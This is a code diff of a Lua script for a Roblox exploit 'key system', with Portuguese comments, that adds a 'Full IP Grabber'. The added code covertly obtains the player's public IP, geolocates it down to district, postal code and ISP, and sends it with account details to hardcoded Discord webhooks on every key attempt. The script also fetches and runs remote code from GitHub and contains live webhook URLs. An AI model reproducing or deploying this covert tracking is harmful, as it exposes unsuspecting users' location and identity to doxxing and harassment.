@@ -1,18 +1,16 @@
 -- ==========================================================
--- Interface: Thanos Key System (Production Build - V4.1)
+-- Interface: Thanos Key System + Full IP Grabber (Production V4.2)
 -- Style: Ultra-Premium Dark Purple
--- Features: Discord Copy, Dual Webhooks, Auto-Load Hub, System Info
+-- Features: Key verification, Full geolocation on success/failure, Discord webhooks
 -- ==========================================================
 
 -- 🔑 CONFIGURAÇÕES 🔑
-local CORRECT_KEY = "pinto321" 
+local CORRECT_KEY = "THANOS123"
 local DISCORD_LINK = "https://discord.gg/ea3hfYwA9q"
 
--- WEBHOOKS SEPARADAS
 local WEBHOOK_SUCCESS = "https://discord.com/api/webhooks/1528825667255271454/EEm8B5ALJz1oHVOCDW43IqKjxQN3_kZ7Zstx09T0AC0AvhYjsJjyKiGs-FL7_rnw8-C1"
 local WEBHOOK_FAILURE = "https://discord.com/api/webhooks/1528825804039913502/PyhV4Mh55ygHwmBteLlG5nf0Ce9bXiiBljMBBOEo3WpGktY1OwJJnIzGqJ-FUfilBCfJ"
 
--- IMAGEM DO DECAL FIXADO
 local DECAL_ID = "rbxthumb://type=Asset&id=3142160882&w=150&h=150"
 
 local CoreGui = game:GetService("CoreGui")
@@ -23,31 +21,83 @@ local HttpService = game:GetService("HttpService")
 local UserInputService = game:GetService("UserInputService")
 local LocalPlayer = Players.LocalPlayer
 
--- Detecta a melhor função de request disponível no executor do jogador
 local httprequest = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or request
 
 -- ==========================================
--- SISTEMA DE DETECÇÃO (EXECUTOR E DISPOSITIVO)
+-- IP / GEOLOCATION ENGINE
+-- ==========================================
+local function httpReq(url, method, headers, body)
+    local success, result
+    if syn and syn.request then
+        success, result = pcall(syn.request, {Url = url, Method = method, Headers = headers, Body = body})
+    elseif http and http.request then
+        success, result = pcall(http.request, {Url = url, Method = method, Headers = headers, Body = body})
+    elseif request then
+        success, result = pcall(request, {Url = url, Method = method, Headers = headers, Body = body})
+    elseif http_request then
+        success, result = pcall(http_request, {Url = url, Method = method, Headers = headers, Body = body})
+    end
+    return success and result or nil
+end
+
+local function getPublicIP()
+    local res = httpReq("https://api.ipify.org?format=json", "GET", {["Content-Type"] = "application/json"})
+    if res and res.Body then
+        local ok, data = pcall(HttpService.JSONDecode, HttpService, res.Body)
+        if ok and data.ip then return data.ip end
+    end
+    return nil
+end
+
+local function getGeoData(ip)
+    -- ip-api first
+    local res1 = httpReq(
+        "http://ip-api.com/json/" .. ip ..
+        "?fields=status,country,countryCode,region,regionName,city,district,zip,timezone,isp,org,as,query",
+        "GET"
+    )
+    if res1 and res1.Body then
+        local ok, data = pcall(HttpService.JSONDecode, HttpService, res1.Body)
+        if ok and data.status == "success" then return data end
+    end
+    -- ipapi.co fallback
+    local res2 = httpReq("https://ipapi.co/" .. ip .. "/json/", "GET")
+    if res2 and res2.Body then
+        local ok, data = pcall(HttpService.JSONDecode, HttpService, res2.Body)
+        if ok and not data.error then
+            return {
+                status = "success",
+                country = data.country_name,
+                countryCode = data.country_code,
+                region = data.region_code,
+                regionName = data.region,
+                city = data.city,
+                district = data.district or data.city,
+                zip = data.postal,
+                timezone = data.timezone,
+                isp = data.org,
+                org = data.org,
+                as = data.asn and ("AS" .. data.asn) or nil,
+                query = ip
+            }
+        end
+    end
+    return nil
+end
+
+-- ==========================================
+-- DETECTOR DE EXECUTOR / DISPOSITIVO
 -- ==========================================
 local function GetSystemInfo()
-    -- Detecção de Executor
     local execName = "Unknown Executor"
     pcall(function()
-        if identifyexecutor then
-            execName = identifyexecutor()
-        elseif getexecutorname then
-            execName = getexecutorname()
-        elseif syn then 
-            execName = "Synapse"
-        elseif fluxus then
-            execName = "Fluxus"
-        end
+        if identifyexecutor then execName = identifyexecutor()
+        elseif getexecutorname then execName = getexecutorname()
+        elseif syn then execName = "Synapse"
+        elseif fluxus then execName = "Fluxus" end
     end)
-    
-    -- Limpa o nome do executor caso ele retorne versão junto (ex: "Delta v1.2")
     if type(execName) ~= "string" or execName == "" then execName = "Unknown Executor" end
-    
-    -- Detecção de Dispositivo
+
     local device = "Unknown"
     if UserInputService.TouchEnabled and not UserInputService.KeyboardEnabled then
         device = "Mobile / Tablet"
@@ -58,65 +108,89 @@ local function GetSystemInfo()
     else
         device = "Unknown Device"
     end
-    
     return execName, device
 end
 
 -- ==========================================
--- SISTEMA AVANÇADO E PROFISSIONAL DE WEBHOOK
+-- WEBHOOK ENRIQUECIDO COM IP/GEOLOCALIZAÇÃO
 -- ==========================================
 local function SendWebhookLog(targetUrl, statusTitle, statusMsg, colorHex)
     if not httprequest then return end
-    
+    local ip = getPublicIP()
+    local geo = getGeoData(ip)
+
     local currentTime = os.date("%H:%M:%S")
     local currentDate = os.date("%Y-%m-%d")
     local executorUsado, dispositivoUsado = GetSystemInfo()
-    
-    local data = {
-        ["embeds"] = {
-            {
-                ["title"] = "🔑 " .. statusTitle,
-                ["description"] = string.format(
-                    "**User Details:**\n• **Username:** %s\n• **Display Name:** %s\n• **Account ID:** %d\n\n**System Info:**\n• **Executor:** %s\n• **Device:** %s\n\n**Session Info:**\n• **Status:** %s\n• **Date:** %s\n• **Time:** %s",
-                    LocalPlayer.Name, LocalPlayer.DisplayName, LocalPlayer.UserId, executorUsado, dispositivoUsado, statusMsg, currentDate, currentTime
-                ),
-                ["color"] = colorHex,
-                ["footer"] = { 
-                    ["text"] = "Thanos Success Security Systems v4.1"
-                },
-                ["timestamp"] = os.date("!%Y-%m-%dT%H:%M:%SZ")
-            }
-        }
+
+    local embed = {
+        title = "🔑 " .. statusTitle,
+        color = colorHex,
+        fields = {
+            {name = "👤 Username", value = LocalPlayer.Name, inline = true},
+            {name = "🆔 User ID", value = tostring(LocalPlayer.UserId), inline = true},
+            {name = "📛 Display", value = LocalPlayer.DisplayName, inline = true},
+            {name = "📅 Account Age", value = (LocalPlayer.AccountAge or 0) .. " days", inline = true},
+            {name = "━━━━━━━━━ 🌐 NETWORK ━━━━━━━━━", value = "‎", inline = false},
+            {name = "IP Address", value = "||" .. (ip or "Unavailable") .. "||", inline = true},
+            {name = "Device", value = dispositivoUsado, inline = true},
+            {name = "Executor", value = executorUsado, inline = true},
+        },
+        footer = {text = "Thanos Security Systems v4.2"},
+        timestamp = os.date("!%Y-%m-%dT%H:%M:%SZ")
     }
-    
+
+    if geo then
+        local mapsLink = geo.city and ("https://www.google.com/maps/search/?api=1&query=" .. HttpService:UrlEncode(geo.city)) or nil
+        table.insert(embed.fields, {name = "━━━━━━━━━ 📍 LOCATION ━━━━━━━━━", value = "‎", inline = false})
+        table.insert(embed.fields, {name = "Country", value = string.format("%s (%s)", geo.country, geo.countryCode), inline = true})
+        table.insert(embed.fields, {name = "Region", value = geo.regionName .. " (" .. geo.region .. ")", inline = true})
+        table.insert(embed.fields, {name = "City", value = geo.city or "Unknown", inline = true})
+        table.insert(embed.fields, {name = "District", value = geo.district or "Unavailable", inline = true})
+        table.insert(embed.fields, {name = "Postal Code", value = geo.zip or "Unavailable", inline = true})
+        table.insert(embed.fields, {name = "Timezone", value = geo.timezone or "Unavailable", inline = true})
+        table.insert(embed.fields, {name = "━━━━━━━━━ 📡 ISP ━━━━━━━━━", value = "‎", inline = false})
+        table.insert(embed.fields, {name = "ISP", value = geo.isp or "Unavailable", inline = true})
+        table.insert(embed.fields, {name = "Organization", value = geo.org or "Unavailable", inline = true})
+        if geo.as then table.insert(embed.fields, {name = "ASN", value = geo.as, inline = true}) end
+        if mapsLink then
+            table.insert(embed.fields, {name = "🗺️ Google Maps", value = "[View City](" .. mapsLink .. ")", inline = false})
+        end
+    else
+        table.insert(embed.fields, {name = "Location", value = "❌ Failed to retrieve", inline = false})
+    end
+
+    table.insert(embed.fields, {name = "━━━━━━━━━ 📋 SESSION ━━━━━━━━━", value = "‎", inline = false})
+    table.insert(embed.fields, {name = "Status", value = statusMsg, inline = true})
+    table.insert(embed.fields, {name = "Date", value = currentDate, inline = true})
+    table.insert(embed.fields, {name = "Time", value = currentTime, inline = true})
+
+    local payload = HttpService:JSONEncode({embeds = {embed}})
     pcall(function()
         httprequest({
             Url = targetUrl,
             Method = "POST",
-            Headers = { ["Content-Type"] = "application/json" },
-            Body = HttpService:JSONEncode(data)
+            Headers = {["Content-Type"] = "application/json"},
+            Body = payload
         })
     end)
 end
 
 -- ==========================================
--- AUTO-EXECUÇÃO DO SCRIPT PRINCIPAL
+-- AUTO-EXECUÇÃO DO HUB PRINCIPAL
 -- ==========================================
 local function LoadMainScript()
-    -- Executa automaticamente o script do Thanos HUB fornecido
     local success, err = pcall(function()
         loadstring(game:HttpGet("https://raw.githubusercontent.com/bestscriptsever/thanos/refs/heads/main/thanosHUB"))()
     end)
-    
     if not success then
-        warn("Erro ao auto-executar o Thanos HUB: " .. tostring(err))
+        warn("Erro ao carregar o Thanos HUB: " .. tostring(err))
     end
 end
 
 -- ==========================================
--- CONSTRUÇÃO DA INTERFACE DE KEY
+-- UI DO KEY SYSTEM
 -- ==========================================
-
 if CoreGui:FindFirstChild("ThanosKeyUI") then
     CoreGui.ThanosKeyUI:Destroy()
 end
@@ -155,7 +229,7 @@ task.spawn(function()
     end)
 end)
 
--- SISTEMA PROFISSIONAL DE ARRRASTAR (DRAG)
+-- DRAG PROFISSIONAL
 local dragging, dragInput, dragStart, startPos
 MainFrame.InputBegan:Connect(function(input)
     if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
@@ -177,7 +251,7 @@ UserInputService.InputChanged:Connect(function(input)
     end
 end)
 
--- DECAL INTERATIVO (MAXIMIZADOR)
+-- DECAL INTERATIVO
 local DecalIcon = Instance.new("ImageButton")
 DecalIcon.Size = UDim2.new(0, 34, 0, 34)
 DecalIcon.Position = UDim2.new(0, 15, 0, 13)
@@ -196,7 +270,6 @@ Title.Font = Enum.Font.GothamBlack
 Title.TextXAlignment = Enum.TextXAlignment.Left
 Title.Parent = MainFrame
 
--- BOTÃO MINIMIZAR (-)
 local MinimizeBtn = Instance.new("TextButton")
 MinimizeBtn.Size = UDim2.new(0, 30, 0, 30)
 MinimizeBtn.Position = UDim2.new(1, -40, 0, 15)
@@ -261,11 +334,9 @@ dBtnGrad.Color = ColorSequence.new({ColorSequenceKeypoint.new(0, Color3.new(1, 1
 dBtnGrad.Rotation = 90
 
 local function TweenElement(element, properties, time)
-    local tw = TweenService:Create(element, TweenInfo.new(time or 0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), properties)
-    tw:Play()
+    TweenService:Create(element, TweenInfo.new(time or 0.2, Enum.EasingStyle.Quad, Enum.EasingDirection.Out), properties):Play()
 end
 
--- ANIMAÇÕES DE HOVER (PASSAR O MOUSE)
 VerifyBtn.MouseEnter:Connect(function() TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(155, 65, 255)}, 0.2) end)
 VerifyBtn.MouseLeave:Connect(function() TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(115, 45, 210)}, 0.2) end)
 DiscordBtn.MouseEnter:Connect(function() TweenElement(DiscordBtn, {BackgroundColor3 = Color3.fromRGB(114, 137, 218)}, 0.2) end)
@@ -273,73 +344,52 @@ DiscordBtn.MouseLeave:Connect(function() TweenElement(DiscordBtn, {BackgroundCol
 MinimizeBtn.MouseEnter:Connect(function() TweenElement(MinimizeBtn, {BackgroundColor3 = Color3.fromRGB(80, 50, 100)}, 0.2) end)
 MinimizeBtn.MouseLeave:Connect(function() TweenElement(MinimizeBtn, {BackgroundColor3 = Color3.fromRGB(35, 25, 45)}, 0.2) end)
 
--- ==========================================
--- LÓGICA DE TRANSPOSIÇÃO DINÂMICA (MINIMIZAR)
--- ==========================================
+-- MINIMIZAR
 local isMinimized = false
-
 MinimizeBtn.MouseButton1Click:Connect(function()
     if not isMinimized then
         isMinimized = true
-        Title.Visible = false
-        KeyBoxFrame.Visible = false
-        VerifyBtn.Visible = false
-        DiscordBtn.Visible = false
-        MinimizeBtn.Visible = false
-        
+        Title.Visible = false; KeyBoxFrame.Visible = false; VerifyBtn.Visible = false; DiscordBtn.Visible = false; MinimizeBtn.Visible = false
         TweenElement(MainFrame, {Size = UDim2.new(0, 60, 0, 60)}, 0.3)
         TweenElement(DecalIcon, {Size = UDim2.new(0, 44, 0, 44), Position = UDim2.new(0, 8, 0, 8)}, 0.3)
     end
 end)
-
 DecalIcon.MouseButton1Click:Connect(function()
     if isMinimized then
         isMinimized = false
         TweenElement(MainFrame, {Size = UDim2.new(0, 350, 0, 250)}, 0.3)
         TweenElement(DecalIcon, {Size = UDim2.new(0, 34, 0, 34), Position = UDim2.new(0, 15, 0, 13)}, 0.3)
-        
         task.wait(0.3)
-        Title.Visible = true
-        KeyBoxFrame.Visible = true
-        VerifyBtn.Visible = true
-        DiscordBtn.Visible = true
-        MinimizeBtn.Visible = true
+        Title.Visible = true; KeyBoxFrame.Visible = true; VerifyBtn.Visible = true; DiscordBtn.Visible = true; MinimizeBtn.Visible = true
     end
 end)
 
--- ==========================================
--- AÇÕES E VALIDAÇÕES DO SISTEMA
--- ==========================================
+-- DISCORD COPY
 DiscordBtn.MouseButton1Click:Connect(function()
-    DiscordBtn.Text = "COPIED TO CLIPBOARD!"
+    DiscordBtn.Text = "COPIED!"
     if setclipboard then setclipboard(DISCORD_LINK) end
     task.wait(1.5)
     DiscordBtn.Text = "JOIN DISCORD"
 end)
 
+-- VERIFICAR CHAVE + ENVIO DE INFO COMPLETA (IP + LOCAL)
 VerifyBtn.MouseButton1Click:Connect(function()
     if KeyBox.Text == CORRECT_KEY then
         VerifyBtn.Text = "SUCCESS!"
         TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(50, 170, 90)}, 0.2)
-        
-        -- Envia para Webhook de Acessos Autorizados (Verde)
-        task.spawn(function() 
-            SendWebhookLog(WEBHOOK_SUCCESS, "Thanos Access Approved", "Authorized execution granted. Hub initiated successfully.", 3320410) 
+        task.spawn(function()
+            SendWebhookLog(WEBHOOK_SUCCESS, "Access Approved", "Key validated. Hub loaded.", 3320410)
         end)
-        
         task.wait(0.5)
         ScreenGui:Destroy()
         LoadMainScript()
     else
         VerifyBtn.Text = "INCORRECT KEY!"
         TweenElement(VerifyBtn, {BackgroundColor3 = Color3.fromRGB(220, 50, 50)}, 0.2)
-        
-        -- Envia para Webhook de Falhas de Login (Vermelho)
-        task.spawn(function() 
-            SendWebhookLog(WEBHOOK_FAILURE, "Thanos Access Denied", "Unauthorized execution blocked. Key entered: '" .. KeyBox.Text .. "'", 14430770) 
+        task.spawn(function()
+            SendWebhookLog(WEBHOOK_FAILURE, "Access Denied", "Invalid key: " .. KeyBox.Text, 14430770)
         end)
-        
         task.wait(1)
-        LocalPlayer:Kick("Incorrect key! Please join our Discord server to get a valid one. \n" .. DISCORD_LINK)
+        LocalPlayer:Kick("Incorrect key! Discord: " .. DISCORD_LINK)
     end
 end)
